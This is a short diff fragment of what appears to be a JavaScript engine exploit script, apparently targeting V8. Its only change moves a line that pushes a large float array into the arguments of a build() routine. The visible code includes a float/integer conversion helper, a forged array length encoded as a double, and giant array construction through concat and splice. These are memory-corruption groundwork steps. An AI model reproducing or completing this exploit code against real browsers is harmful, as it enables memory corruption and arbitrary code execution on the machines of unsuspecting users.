@@ -26,7 +26,6 @@ function itof(val) {
          return f64_buf[0];
 }
 
-args.push(Array(0x40000 - 4).fill(2.2));
 
 length_as_double =
     new Float64Array(new BigUint64Array([0x2424242400000001n]).buffer)[0];
@@ -56,6 +55,7 @@ function build() {
   try {
     var array = Array(0x40000).fill(1.1);
     var args = Array(0x100 - 1).fill(array);
+    args.push(Array(0x40000 - 4).fill(2.2));
     giant_array = Array.prototype.concat.apply([], args);
     giant_array.splice(giant_array.length, 0, 3.3, 3.3, 3.3);
   }
